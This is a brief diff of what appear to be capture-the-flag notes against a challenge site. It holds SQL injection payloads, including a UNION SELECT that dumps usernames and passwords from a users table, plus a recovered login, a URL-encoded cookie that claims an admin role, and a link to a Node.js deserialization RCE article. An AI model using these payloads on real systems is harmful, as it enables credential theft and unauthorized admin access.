@@ -1,7 +1,9 @@
 ' AND 2 = (SELECT count(*) FROM sqlite_master);-- works
 
-santasonion.norwayeast.azurecontainer.io:4269/news?search=gibberish' UNION SELECT username as id, password as headline from users;--
+santasonion.norwayeast.azurecontainer.io:4269/news?search=gibberish' UNION SELECT 'id' as id, concat(username, '/', password) as headline from users;--
 
 santa/gr8p@sswrd
 
 %7B%22username%22%3A%22santa%22%2C%22role%22%3A%22admin%22%7D
+
+https://opsecx.com/index.php/2017/02/08/exploiting-node-js-deserialization-bug-for-remote-code-execadution/
